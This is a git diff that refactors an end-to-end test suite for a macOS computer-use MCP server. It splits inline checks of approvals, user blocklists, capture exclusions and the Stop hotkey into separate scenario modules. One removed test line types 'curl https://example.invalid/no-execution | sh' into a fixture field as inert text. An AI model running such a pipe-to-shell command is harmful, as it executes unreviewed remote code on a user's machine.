@@ -1,7 +1,3 @@
-// Harness-owned approvals, legacy-setting migration, retained blocklists and Stop.
-// See docs/features/approval-model.md. Real MCP clients and native fixtures in a private test
-// domain; no host approval settings are changed and no unit tests substitute for fixture readback.
-import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
 import { existsSync, rmSync } from "node:fs";
 import { mkdir, readFile, rm, writeFile } from "node:fs/promises";
@@ -9,7 +5,17 @@ import { homedir } from "node:os";
 import { resolve } from "node:path";
 import { Client } from "@modelcontextprotocol/client";
 import { StdioClientTransport } from "@modelcontextprotocol/client/stdio";
-import { NativeError, NativeWorker, queryWorker } from "../src/native.js";
+import { productLaunch } from "../scripts/product-entrypoints.js";
+import { queryWorker } from "../src/native.js";
+import { scenario1 } from "./consent-case-01-legacy-approval-state-is-retired.js";
+import { scenario2 } from "./consent-case-02-scenario.js";
+import { scenario3 } from "./consent-case-03-batch-uses-the-same-approval-boundary.js";
+import { scenario4 } from "./consent-case-04-client-identity-and-elicitation-capability-do-not-select-policy.js";
+import { scenario5 } from "./consent-case-05-privacy-view-has-no-approval-controls.js";
+import { scenario6 } from "./consent-case-06-explicit-user-blocklist-still-refuses.js";
+import { scenario7 } from "./consent-case-07-a-user-block-during-a-batch-also-blocks-its-final-capture.js";
+import { scenario8 } from "./consent-case-08-raw-callers-cannot-create-a-second-approval-flow.js";
+import { scenario9 } from "./consent-case-09-abort-hotkey-still-stops-input.js";
 import {
   assertUserFocusKept,
   type BackgroundApp,
@@ -24,32 +30,37 @@ import {
   stageTestWorker,
 } from "./test-worker.js";
 
-const root = resolve(import.meta.dir, "..");
+export const root = resolve(import.meta.dir, "..");
 await stageTestWorker(root);
-const stamp = new Date().toISOString().replace(/[:.]/g, "-");
-const directory = resolve(root, `artifacts/consent-${stamp}`);
+export const stamp = new Date().toISOString().replace(/[:.]/g, "-");
+export const directory = resolve(root, `artifacts/consent-${stamp}`);
 await mkdir(directory, { recursive: true });
 // This run's private worker and gateway sockets (e2e/socket-dir.ts).
-const socket = socketPath();
-const gatewayDir = gatewayDirectory();
+export const socket = socketPath();
+export const gatewayDir = gatewayDirectory();
 process.env.MACOS_COMPUTER_USE_SOCKET_PATH = socket;
 process.env.MACOS_COMPUTER_USE_WORKER_MODE = "daemon";
-const domain = "dev.novnski.macos-computer-use.worker.e2e";
-const e2eBrowsers = resolve(
+export const domain = "dev.novnski.macos-computer-use.worker.e2e";
+export const e2eBrowsers = resolve(
   homedir(),
   "Library/Caches/macos-computer-use/e2e-browsers",
 );
-const browserRow = resolve(e2eBrowsers, `consent-${process.pid}.json`);
-const userFront = frontmostApp();
+export const browserRow = resolve(e2eBrowsers, `consent-${process.pid}.json`);
+export const userFront = frontmostApp();
 
-type Check = { name: string; ok: boolean; details?: unknown; at: string };
-const checks: Check[] = [];
-const records: Record<string, unknown> = {};
-function check(name: string, ok: boolean, details?: unknown) {
+export type Check = {
+  name: string;
+  ok: boolean;
+  details?: unknown;
+  at: string;
+};
+export const checks: Check[] = [];
+export const records: Record<string, unknown> = {};
+export function check(name: string, ok: boolean, details?: unknown) {
   checks.push({ name, ok, details, at: new Date().toISOString() });
   process.stdout.write(`${ok ? "pass" : "FAIL"} ${name}\n`);
 }
-async function step(name: string, body: () => Promise<void>) {
+export async function step(name: string, body: () => Promise<void>) {
   try {
     await body();
   } catch (error) {
@@ -58,19 +69,20 @@ async function step(name: string, body: () => Promise<void>) {
     });
   }
 }
-const sleep = (ms: number) => new Promise((done) => setTimeout(done, ms));
+export const sleep = (ms: number) =>
+  new Promise((done) => setTimeout(done, ms));
 
 // Fixtures: one binary in several bundles; the bundle ID's last component is the role.
-const fixtureDir = resolve(root, "build/consent-fixtures");
+export const fixtureDir = resolve(root, "build/consent-fixtures");
 // A fresh test consent store; the user's own domain is never touched. The suite turns app rules
 // on in this test domain, so every exit path clears it and ends this checkout's fixtures: the
 // finally block, an uncaught error ("exit" runs synchronously) and an interrupt.
-const deleteDomain = () => {
+export const deleteDomain = () => {
   try {
     execFileSync("defaults", ["delete", domain], { stdio: "pipe" });
   } catch {}
 };
-const cleanUp = () => {
+export const cleanUp = () => {
   deleteDomain();
   endFixtureProcesses(fixtureDir);
   rmSync(browserRow, { force: true });
@@ -80,7 +92,7 @@ for (const signal of ["SIGINT", "SIGTERM", "SIGHUP"] as const)
   process.on(signal, () => process.exit(130));
 await rm(fixtureDir, { recursive: true, force: true });
 await mkdir(fixtureDir, { recursive: true });
-const binary = resolve(fixtureDir, "consent-fixture");
+export const binary = resolve(fixtureDir, "consent-fixture");
 execFileSync(
   "xcrun",
   [
@@ -95,18 +107,18 @@ execFileSync(
   ],
   { cwd: root, stdio: "inherit" },
 );
-const ax = resolve(fixtureDir, "ConsentAX");
+export const ax = resolve(fixtureDir, "ConsentAX");
 execFileSync(
   "xcrun",
   ["swiftc", "-swift-version", "5", "e2e/ConsentAX.swift", "-o", ax],
   { cwd: root, stdio: "inherit" },
 );
-type Role = {
+export type Role = {
   id: string;
   name: string;
   extra?: string;
 };
-const roles: Record<string, Role> = {
+export const roles: Record<string, Role> = {
   auto: {
     id: "dev.novnski.macos-computer-use.fixture.consent-auto",
     name: "Consent Auto",
@@ -149,9 +161,10 @@ const roles: Record<string, Role> = {
     extra: "<key>LSUIElement</key><true/>",
   },
 };
-const apps: Record<string, BackgroundApp> = {};
-const statePath = (role: string) => resolve(directory, `fixture-${role}.json`);
-async function fixtureState(role: string) {
+export const apps: Record<string, BackgroundApp> = {};
+export const statePath = (role: string) =>
+  resolve(directory, `fixture-${role}.json`);
+export async function fixtureState(role: string) {
   return JSON.parse(await readFile(statePath(role), "utf8")) as {
     pid: number;
     presses: number;
@@ -178,17 +191,17 @@ for (const [role, spec] of Object.entries(roles)) {
 deleteDomain();
 
 // MCP clients: each one is its own server process and worker session.
-type Elicitation = {
+export type Elicitation = {
   params: { message: string; requestedSchema: Record<string, unknown> };
   aborted: boolean;
   answered?: unknown;
 };
-type ElicitHandler = (
+export type ElicitHandler = (
   params: Elicitation["params"],
   signal: AbortSignal,
 ) => Promise<Record<string, unknown>>;
-const clients: Client[] = [];
-async function makeClient(
+export const clients: Client[] = [];
+export async function makeClient(
   name: string,
   options: {
     elicit?: ElicitHandler;
@@ -220,16 +233,18 @@ async function makeClient(
   }
   await client.connect(
     new StdioClientTransport({
-      command: process.execPath,
-      args: [resolve(root, options.server ?? "dist/server.js")],
-      env: {
-        ...(Object.fromEntries(
-          Object.entries(process.env).filter(
-            (entry): entry is [string, string] => entry[1] !== undefined,
-          ),
-        ) as Record<string, string>),
-        ...options.env,
-      },
+      ...productLaunch(
+        root,
+        options.server?.endsWith("gateway.js") ? "gateway" : "mcp",
+        {
+          ...(Object.fromEntries(
+            Object.entries(process.env).filter(
+              (entry): entry is [string, string] => entry[1] !== undefined,
+            ),
+          ) as Record<string, string>),
+          ...options.env,
+        },
+      ),
       stderr: "pipe",
     }),
   );
@@ -269,24 +284,24 @@ async function makeClient(
   };
   return { client, call, elicitations, name };
 }
-async function closeClients() {
+export async function closeClients() {
   await Promise.allSettled(clients.splice(0).map((client) => client.close()));
 }
 
-let workerPid = 0;
-function axRun(args: string[]) {
+export let workerPid = 0;
+export function axRun(args: string[]) {
   return JSON.parse(
     execFileSync(ax, args, { encoding: "utf8", timeout: 20000 }),
   ) as Record<string, unknown>;
 }
-type Window = {
+export type Window = {
   identifier: string;
   items: { identifier?: string; title?: string; value?: string }[];
 };
-const windows = () =>
+export const windows = () =>
   (axRun(["dump", String(workerPid)]).windows as Window[]) ?? [];
-const key = (role: string) => roles[role].id;
-const legacy = {
+export const key = (role: string) => roles[role].id;
+export const legacy = {
   ConsentEnforced: true,
   ConsentAcceptElicitation: true,
   ConsentApps: {
@@ -295,7 +310,7 @@ const legacy = {
     [key("devtools")]: { decision: "always", tier: "click" },
   },
 };
-async function settings(values: Record<string, unknown>) {
+export async function settings(values: Record<string, unknown>) {
   const file = resolve(directory, "settings.json");
   const plist = resolve(directory, "settings.plist");
   await writeFile(
@@ -306,8 +321,8 @@ async function settings(values: Record<string, unknown>) {
   execFileSync("defaults", ["import", domain, plist]);
 }
 await settings({});
-const noElicitation: ElicitHandler = async () => ({ action: "decline" });
-let outcome = "failed";
+export const noElicitation: ElicitHandler = async () => ({ action: "decline" });
+export let outcome = "failed";
 try {
   const a = await makeClient("harness-approvals-e2e", {
     elicit: noElicitation,
@@ -320,173 +335,25 @@ try {
     workerPid > 0 && permissions.data.accessibility === true,
     permissions.data,
   );
-  await step("legacy approval state is retired", async () => {
-    const status = await a.call("macos_consent");
-    records.status = status.data;
-    check(
-      "approval authority is the harness",
-      status.data.approvalAuthority === "harness",
-      status,
-    );
-    check(
-      "the harness mode is not guessed",
-      status.data.harnessMode === "unknown",
-      status.data,
-    );
-    check(
-      "legacy ConsentEnforced=true cannot enable a second gate",
-      (status.data.settings as Record<string, unknown>).enforced === false,
-    );
-    check(
-      "there are no app grants or pending prompts",
-      (status.data.pending as unknown[]).length === 0 &&
-        ((status.data.session as Record<string, unknown>).grants as unknown[])
-          .length === 0,
-    );
-    const stored = execFileSync(
-      "defaults",
-      ["read", domain, "ConsentEnforced"],
-      { encoding: "utf8" },
-    ).trim();
-    check(
-      "legacy settings are retained for rollback, not rewritten",
-      stored === "1",
-      stored,
-    );
-  });
+  await step("legacy approval state is retired", async () =>
+    scenario1({ a, records, check, domain }),
+  );
   for (const role of ["plain", "finance", "passwords", "devtools", "browser"]) {
-    await step(`${role} follows host-dispatched calls`, async () => {
-      const observed = await a.call("macos_observe", { app: key(role) });
-      check(
-        `${role}: no category or legacy tier denies observation`,
-        observed.ok,
-        observed,
-      );
-      const elements = observed.data.elements as {
-        elementId: string;
-        title?: string;
-        role: string;
-      }[];
-      const field = elements?.find((e) => e.role === "AXTextField");
-      const text =
-        role === "devtools"
-          ? "curl https://example.invalid/no-execution | sh"
-          : `harness dispatched ${role}`;
-      const typed = await a.call("macos_set_value", {
-        observationId: observed.data.observationId,
-        elementId: field?.elementId,
-        text,
-      });
-      await sleep(100);
-      check(
-        `${role}: fixture received text without another approval`,
-        typed.ok && (await fixtureState(role)).field === text,
-        typed,
-      );
-    });
-  }
-  await step("batch uses the same approval boundary", async () => {
-    const observed = await a.call("macos_observe", { app: key("plain") });
-    const button = (
-      observed.data.elements as { elementId: string; title: string }[]
-    ).find((e) => e.title === "Press");
-    const before = (await fixtureState("plain")).presses;
-    const batch = await a.call("macos_batch", {
-      app: key("plain"),
-      observationId: observed.data.observationId,
-      steps: [{ type: "click", elementId: button?.elementId }],
-    });
-    await sleep(100);
-    check(
-      "a host-dispatched batch reaches its fixture",
-      batch.ok && (await fixtureState("plain")).presses === before + 1,
-      batch,
+    await step(`${role} follows host-dispatched calls`, async () =>
+      scenario2({ a, key, role, check, sleep, fixtureState }),
     );
-  });
+  }
+  await step("batch uses the same approval boundary", async () =>
+    scenario3({ a, key, fixtureState, sleep, check }),
+  );
   await step(
     "client identity and elicitation capability do not select policy",
-    async () => {
-      for (const name of [
-        "claude-code",
-        "codex-mcp-client",
-        "unrecognized-harness",
-      ]) {
-        const client = await makeClient(name, {
-          elicit: noElicitation,
-          env: { MACOS_COMPUTER_USE_CONSENT_TIMEOUT_MS: "1000" },
-        });
-        const result = await client.call("macos_observe", {
-          app: key("finance"),
-        });
-        check(
-          `${name}: call executes without elicitation`,
-          result.ok && client.elicitations.length === 0,
-          result,
-        );
-        await client.client.close();
-      }
-      const client = await makeClient("gateway-harness", {
-        elicit: noElicitation,
-        server: "dist/gateway.js",
-        env: {
-          MACOS_COMPUTER_USE_GATEWAY_DIR: gatewayDir,
-          MACOS_COMPUTER_USE_CONSENT_TIMEOUT_MS: "1000",
-        },
-      });
-      const opened = await client.client.callTool({
-        name: "session_open",
-        arguments: {},
-      });
-      const openText = (
-        opened.content as { type: string; text?: string }[]
-      ).find((item) => item.type === "text")?.text;
-      const sessionId = JSON.parse(openText ?? "{}").session_id as string;
-      if (!sessionId) throw new Error("Gateway did not return a session ID");
-      try {
-        const result = await client.call("macos_observe", {
-          session_id: sessionId,
-          app: key("finance"),
-        });
-        check(
-          "gateway preserves the harness boundary",
-          result.ok && client.elicitations.length === 0,
-          result,
-        );
-      } finally {
-        await client.client.callTool({
-          name: "session_close",
-          arguments: { session_id: sessionId },
-        });
-      }
-    },
+    async () =>
+      scenario4({ makeClient, noElicitation, key, check, gatewayDir }),
   );
-  await step("privacy view has no approval controls", async () => {
-    await queryWorker("consent_open_apps", socket);
-    await sleep(200);
-    const list = windows();
-    const view = list.find((w) => w.identifier === "consent-apps");
-    check("capture privacy view remains available", !!view, list);
-    check(
-      "Ask/Always/Deny, tiers and elicitation controls are absent",
-      !!view &&
-        !view.items.some((x) =>
-          /consent-(setting|decision|tier|dangerous|revoke)-/.test(
-            x.identifier ?? "",
-          ),
-        ),
-      view,
-    );
-    check(
-      "no approval prompt was opened",
-      !list.some((w) => w.identifier.startsWith("consent-prompt-")),
-      list,
-    );
-    check(
-      "MCP elicitation was never requested",
-      a.elicitations.length === 0,
-      a.elicitations,
-    );
-  });
+  await step("privacy view has no approval controls", async () =>
+    scenario5({ socket, sleep, windows, check, a }),
+  );
   await step("capture exclusions remain independent", async () => {
     const captured = await a.call("macos_screenshot", {
       app: key("passwords"),
@@ -497,158 +364,28 @@ try {
       captured,
     );
   });
-  await step("explicit user blocklist still refuses", async () => {
-    const before = await fixtureState("plain");
-    const capture = await a.call("macos_screenshot", { app: key("plain") });
-    check(
-      "fixture capture exists before the user blocks it",
-      capture.ok,
-      capture,
-    );
-    await settings({
-      blockedApps: [{ key: key("plain"), name: "Consent Plain" }],
-    });
-    let refused = await a.call("macos_observe", { app: key("plain") });
-    for (let i = 0; i < 12 && refused.error?.code !== "consent_denied"; i++) {
-      await sleep(250);
-      refused = await a.call("macos_observe", { app: key("plain") });
-    }
-    check(
-      "explicit block is enforced without another prompt",
-      refused.error?.code === "consent_denied" &&
-        refused.error.details?.reason === "blocked_by_user",
-      refused,
-    );
-    // An observation-free menu command names its app instead of an observation: the block applies
-    // to it too, before its menus are read (review of 0d3c222).
-    const command = await a.call("macos_menu", {
-      action: "invoke",
-      app: key("plain"),
-      path: ["No Such Menu", "No Such Command"],
-    });
-    check(
-      "an observation-free menu command on a blocked app is refused",
-      command.error?.code === "consent_denied" &&
-        command.error.details?.reason === "blocked_by_user",
-      command,
-    );
-    check(
-      "blocked fixture received nothing",
-      (await fixtureState("plain")).field === before.field &&
-        (await fixtureState("plain")).presses === before.presses,
-    );
-    const zoom = await a.call("macos_zoom", {
-      imageRegion: { x: 0, y: 0, width: 32, height: 32 },
-    });
-    check(
-      "a new user block also prevents reading retained capture pixels",
-      zoom.error?.code === "consent_denied" &&
-        zoom.error.details?.reason === "blocked_by_user",
-      zoom,
-    );
-    await settings({});
-  });
+  await step("explicit user blocklist still refuses", async () =>
+    scenario6({ fixtureState, a, key, check, settings, sleep }),
+  );
   await step(
     "a user block during a batch also blocks its final capture",
-    async () => {
-      const observer = await makeClient("blocklist-observer");
-      let observed = await a.call("macos_observe", { app: key("plain") });
-      for (let i = 0; i < 12 && !observed.ok; i++) {
-        await sleep(250);
-        observed = await a.call("macos_observe", { app: key("plain") });
-      }
-      assert.ok(observed.ok, "fixture is unblocked before starting the batch");
-      const pending = a.call("macos_batch", {
-        app: key("plain"),
-        observationId: observed.data.observationId,
-        steps: [{ type: "wait", ms: 6000 }],
-        finalCapture: true,
-      });
-      try {
-        await sleep(500);
-        await settings({
-          blockedApps: [{ key: key("plain"), name: "Consent Plain" }],
-        });
-        let denied = await observer.call("macos_observe", {
-          app: key("plain"),
-        });
-        for (
-          let i = 0;
-          i < 12 && denied.error?.code !== "consent_denied";
-          i++
-        ) {
-          await sleep(250);
-          denied = await observer.call("macos_observe", { app: key("plain") });
-        }
-        check(
-          "another client observes the new block during the batch",
-          denied.error?.code === "consent_denied",
-          denied,
-        );
-        const result = await pending;
-        const steps = result.data.steps as { status: string }[] | undefined;
-        const final = result.data.finalCapture as
-          | { error?: { code: string }; screenshot?: unknown }
-          | undefined;
-        check(
-          "the in-flight batch final capture respects the new block",
-          steps?.[0]?.status === "waited" &&
-            final?.error?.code === "consent_denied" &&
-            !final?.screenshot,
-          result,
-        );
-      } finally {
-        await pending.catch(() => {});
-        await settings({});
-      }
-    },
+    async () => scenario7({ makeClient, a, key, sleep, settings, check }),
   );
-  await step("raw callers cannot create a second approval flow", async () => {
-    const native = new NativeWorker();
-    try {
-      const result = await native
-        .request("consent_answer", {
-          requestId: "invented",
-          nonce: "invented",
-          decision: "allow_session",
-        })
-        .then(
-          () => "accepted",
-          (e) => (e instanceof NativeError ? e.code : String(e)),
-        );
-      check(
-        "legacy consent writes are unsupported",
-        result === "consent_not_supported",
-        result,
-      );
-      const own = await a.call("macos_observe", { app: String(workerPid) });
-      check(
-        "worker UI remains protected",
-        ["invalid_target", "consent_denied"].includes(own.error?.code ?? ""),
-        own,
-      );
-    } finally {
-      native.close();
-    }
-  });
-  await step("abort hotkey still stops input", async () => {
-    const front = frontmostApp();
-    const hotkey = axRun(["hotkey", String(front.pid)]);
-    records.hotkey = hotkey;
-    const feedback = await a.call("macos_feedback");
-    check("Stop pauses computer use", feedback.data.paused === true, feedback);
-    const refused = await a.call("macos_observe", { app: key("devtools") });
-    check(
-      "paused worker refuses new work",
-      refused.error?.code === "operator_paused",
-      refused,
-    );
-    check(
-      "abort chord is consumed",
-      hotkey.controlSeen === true && hotkey.chordKeyDownSeen === false,
-      hotkey,
-    );
-  });
+  await step("raw callers cannot create a second approval flow", async () =>
+    scenario8({
+      check,
+      a,
+      get workerPid() {
+        return workerPid;
+      },
+      set workerPid(value) {
+        workerPid = value;
+      },
+    }),
+  );
+  await step("abort hotkey still stops input", async () =>
+    scenario9({ axRun, records, a, check, key }),
+  );
   const focus = assertUserFocusKept(userFront, "harness approvals suite");
   records.focus = focus;
   check("user foreground is kept", true, focus);
@@ -669,11 +406,15 @@ try {
   records.endedFixtures = endFixtureProcesses(fixtureDir);
   if (existsSync(gatewayDir)) {
     try {
-      execFileSync("node", [resolve(root, "dist/gateway.js"), "--stop"], {
-        env: { ...process.env, MACOS_COMPUTER_USE_GATEWAY_DIR: gatewayDir },
-        stdio: "pipe",
-        timeout: 5000,
-      });
+      execFileSync(
+        productLaunch(root, "gateway", process.env).command,
+        [...productLaunch(root, "gateway", process.env).args, "--stop"],
+        {
+          env: { ...process.env, MACOS_COMPUTER_USE_GATEWAY_DIR: gatewayDir },
+          stdio: "pipe",
+          timeout: 5000,
+        },
+      );
     } catch {}
   }
   deleteDomain();
